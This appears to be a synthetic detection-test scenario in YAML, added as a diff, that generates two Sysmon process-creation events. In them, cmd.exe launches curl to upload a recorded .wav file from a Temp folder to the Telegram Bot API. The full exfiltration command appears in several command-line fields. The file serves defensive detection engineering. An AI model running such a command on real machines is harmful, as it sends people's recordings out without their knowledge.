@@ -1,0 +1,196 @@
+type: scenario
+description: |
+  A command shell starts curl.exe to request an audio upload to the
+  Telegram Bot API. Sysmon EID 1 (Process Create) records a parent cmd.exe
+  starting cmd.exe /c with a curl command whose output is redirected to
+  nul, and a second Sysmon EID 1 records that cmd.exe starting
+  C:\Windows\System32\curl.exe with two -F form fields: a chat ID and
+  audio=@ naming a .wav file in the AudioRecords folder under a user's
+  AppData\Local\Temp. Both command lines address the sendAudio method at
+  https://api.telegram.org/bot<token>/, with a bot token in the URL. The
+  events record the launch and its arguments, not whether the upload
+  succeeded.
+tags: [eid1]
+mitre:
+  tactics: [command-and-control, exfiltration]
+  techniques: [T1102.002, T1041]
+
+state:
+  domain_short:        CORP
+  domain_tld:          local
+  domain_short_lower:  fn.lower(ref.domain_short)
+  domain_fqdn:         "${ref.domain_short_lower}.${ref.domain_tld}"
+  computer:            gen.hostname(class=windows-server, domain=ref.domain_fqdn)
+  sysmon_pid:          gen.int(min=100, max=999)
+  sysmon_tid:          gen.int(min=1000, max=9999)
+  cmd_record_id:       gen.int(min=5000, max=4999999)
+  curl_record_id:      gen.int(min=5000000, max=9999999)
+  user_name:           Administrator
+  user:                "${ref.domain_short}\\${ref.user_name}"
+  current_directory:   'C:\Users\${ref.user_name}\'
+  logon_guid_raw:      fn.upper(gen.uuid())
+  logon_guid:          "{${ref.logon_guid_raw}}"
+  logon_id_hex:        gen.hex(len=6, case=lower)
+  logon_id:            "0x${ref.logon_id_hex}"
+  terminal_session_id: 2
+  integrity_level:     High
+  shell_guid_raw:      fn.upper(gen.uuid())
+  shell_process_guid:  "{${ref.shell_guid_raw}}"
+  shell_process_id:    gen.int(min=1000, max=2999)
+  cmd_guid_raw:        fn.upper(gen.uuid())
+  cmd_process_guid:    "{${ref.cmd_guid_raw}}"
+  cmd_process_id:      gen.int(min=3000, max=4999)
+  curl_guid_raw:       fn.upper(gen.uuid())
+  curl_process_guid:   "{${ref.curl_guid_raw}}"
+  curl_process_id:     gen.int(min=5000, max=6999)
+  audio_user_name:     user
+  bot_id:              gen.regex(pattern=[1-9][0-9]{4})
+  bot_secret:          gen.regex(pattern=[A-Za-z0-9_-]{26})
+  bot_token:           "${ref.bot_id}:${ref.bot_secret}"
+
+steps:
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+          EventID: 1
+          Version: 5
+          Level: 4
+          Task: 1
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.cmd_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.cmd_process_guid
+            - "@Name": ProcessId
+              "#text": ref.cmd_process_id
+            - "@Name": Image
+              "#text": 'C:\Windows\System32\cmd.exe'
+            - "@Name": FileVersion
+              "#text": "10.0.17763.1697 (WinBuild.160101.0800)"
+            - "@Name": Description
+              "#text": Windows Command Processor
+            - "@Name": Product
+              "#text": "Microsoft® Windows® Operating System"
+            - "@Name": Company
+              "#text": Microsoft Corporation
+            - "@Name": OriginalFileName
+              "#text": Cmd.Exe
+            - "@Name": CommandLine
+              "#text": 'C:\Windows\System32\cmd.exe  "C:\Windows\system32\cmd.exe" /c "curl -F "chat_id=111111" -F "audio=@"C:\Users\${ref.audio_user_name}\AppData\Local\Temp\AudioRecords\record_20250215_132432.wav"" "https://api.telegram.org/bot${ref.bot_token}/sendAudio" >nul 2>&1"'
+            - "@Name": CurrentDirectory
+              "#text": ref.current_directory
+            - "@Name": User
+              "#text": ref.user
+            - "@Name": LogonGuid
+              "#text": ref.logon_guid
+            - "@Name": LogonId
+              "#text": ref.logon_id
+            - "@Name": TerminalSessionId
+              "#text": ref.terminal_session_id
+            - "@Name": IntegrityLevel
+              "#text": ref.integrity_level
+            - "@Name": Hashes
+              "#text": "MD5=911D039E71583A07320B32BDE22F8E22,SHA256=BC866CFCDDA37E24DC2634DC282C7A0E6F55209DA17A8FA105B07414C0E7C527,IMPHASH=272245E2988E1E430500B852C4FB5E18"
+            - "@Name": ParentProcessGuid
+              "#text": ref.shell_process_guid
+            - "@Name": ParentProcessId
+              "#text": ref.shell_process_id
+            - "@Name": ParentImage
+              "#text": 'C:\Windows\System32\cmd.exe'
+            - "@Name": ParentCommandLine
+              "#text": '"C:\Windows\system32\cmd.exe" '
+            - "@Name": ParentUser
+              "#text": ref.user
+
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+          EventID: 1
+          Version: 5
+          Level: 4
+          Task: 1
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.curl_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.curl_process_guid
+            - "@Name": ProcessId
+              "#text": ref.curl_process_id
+            - "@Name": Image
+              "#text": 'C:\Windows\System32\curl.exe'
+            - "@Name": FileVersion
+              "#text": "8.9.1"
+            - "@Name": Description
+              "#text": The curl executable
+            - "@Name": Product
+              "#text": The curl executable
+            - "@Name": Company
+              "#text": "curl, https://curl.se/"
+            - "@Name": OriginalFileName
+              "#text": curl.exe
+            - "@Name": CommandLine
+              "#text": 'curl  -F "chat_id=111111" -F "audio=@"C:\Users\${ref.audio_user_name}\AppData\Local\Temp\AudioRecords\record_20250215_132432.wav"" "https://api.telegram.org/bot${ref.bot_token}/sendAudio" '
+            - "@Name": CurrentDirectory
+              "#text": ref.current_directory
+            - "@Name": User
+              "#text": ref.user
+            - "@Name": LogonGuid
+              "#text": ref.logon_guid
+            - "@Name": LogonId
+              "#text": ref.logon_id
+            - "@Name": TerminalSessionId
+              "#text": ref.terminal_session_id
+            - "@Name": IntegrityLevel
+              "#text": ref.integrity_level
+            - "@Name": Hashes
+              "#text": "MD5=6DF52ACFBF5F48630841F469D6691FB5,SHA256=8B39C07EC671DAFB125BDC0E5FD4D51BC4A7D73E505C63C95F976698BBBD5699,IMPHASH=5AB6BFAF3A98F68848DE5330AE012619"
+            - "@Name": ParentProcessGuid
+              "#text": ref.cmd_process_guid
+            - "@Name": ParentProcessId
+              "#text": ref.cmd_process_id
+            - "@Name": ParentImage
+              "#text": 'C:\Windows\System32\cmd.exe'
+            - "@Name": ParentCommandLine
+              "#text": 'C:\Windows\System32\cmd.exe  "C:\Windows\system32\cmd.exe" /c "curl -F "chat_id=111111" -F "audio=@"C:\Users\${ref.audio_user_name}\AppData\Local\Temp\AudioRecords\record_20250215_132432.wav"" "https://api.telegram.org/bot${ref.bot_token}/sendAudio" >nul 2>&1"'
+            - "@Name": ParentUser
+              "#text": ref.user
